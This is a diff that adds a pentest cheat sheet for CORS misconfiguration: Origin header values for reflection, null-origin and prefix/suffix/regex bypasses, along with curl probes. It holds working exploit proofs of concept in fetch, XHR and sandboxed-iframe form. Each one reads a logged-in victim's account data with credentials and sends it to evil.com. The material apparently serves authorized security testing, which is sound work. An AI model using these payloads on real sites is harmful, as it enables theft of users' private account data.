@@ -1,0 +1,57 @@
+# CORS Misconfiguration — test matrix + exploit PoC
+# A permissive ACAO is only reportable if credentialed cross-origin reads are
+# possible (ACAC: true, or a token the attacker origin can read). Prove exfil.
+# Authorized targets only.
+#
+# TEST: send each Origin, inspect the response's Access-Control-Allow-Origin (ACAO)
+# and Access-Control-Allow-Credentials (ACAC). The dangerous combo is a reflected
+# or over-broad ACAO *with* ACAC: true on an endpoint that returns user data.
+
+# ── Origin values to send (watch the reflected ACAO) ──────────────────────────
+Origin: https://evil.com                       # reflected verbatim = vuln (if ACAC true)
+Origin: null                                    # "ACAO: null" is exploitable (sandboxed iframe/data:)
+Origin: https://target.com.evil.com             # suffix trick — trusted host as prefix
+Origin: https://eviltarget.com                  # substring("target.com") check bypass
+Origin: https://target.com.evil.com
+Origin: https://evil.target.com                 # if *.target.com is trusted and sub is takeable
+Origin: https://target.com%60.evil.com
+Origin: https://target.com\.evil.com
+Origin: http://target.com                       # http accepted on an https app? downgrade
+Origin: https://sub.target.com                  # any-subdomain trust → takeover a sub → CORS
+
+# ── Prefix / suffix / regex weaknesses ────────────────────────────────────────
+Origin: https://target.com.attacker.com         # app does startsWith("https://target.com")
+Origin: https://attacker.com/target.com          # app does includes("target.com")
+Origin: https://nottarget.com                    # app does endsWith("target.com")? ("not"+)
+Origin: https://targetXcom                        # regex dot not escaped: target.com matches targetXcom
+
+# ── "null" origin triggers (how to actually send Origin: null) ────────────────
+# 1) Redirect through a data: / sandboxed iframe:
+#    <iframe sandbox="allow-scripts" srcdoc="<script>fetch('https://api.target/me',{credentials:'include'}).then(r=>r.text()).then(d=>fetch('https://evil/?'+btoa(d)))</script>">
+# 2) A cross-origin <meta refresh> to data:text/html
+
+# ── Exploit PoC (host on evil.com, visit as a logged-in victim) ───────────────
+<script>
+fetch('https://api.target.com/account', {credentials:'include'})
+  .then(r => r.text())
+  .then(d => fetch('https://evil.com/steal?d=' + encodeURIComponent(btoa(d))));
+</script>
+
+# ── XHR variant (older browsers / explicit) ───────────────────────────────────
+<script>
+var x = new XMLHttpRequest();
+x.open('GET','https://api.target.com/account',true);
+x.withCredentials = true;
+x.onload = function(){ new Image().src='https://evil.com/?d='+btoa(x.responseText); };
+x.send();
+</script>
+
+# ── curl probes (read ACAO/ACAC quickly) ──────────────────────────────────────
+# curl -s -I -H "Origin: https://evil.com" https://api.target.com/account | grep -i access-control
+# curl -s -I -H "Origin: null"            https://api.target.com/account | grep -i access-control
+# Preflight:
+# curl -s -I -X OPTIONS -H "Origin: https://evil.com" -H "Access-Control-Request-Method: PUT" https://api.target.com/account | grep -i access-control
+
+# ── NOT reportable alone ──────────────────────────────────────────────────────
+# ACAO: *  WITHOUT  ACAC: true  → browsers block credentialed reads → no exfil → N/A
+# (unless the endpoint itself returns a secret with no auth — then it's an exposure, not CORS)
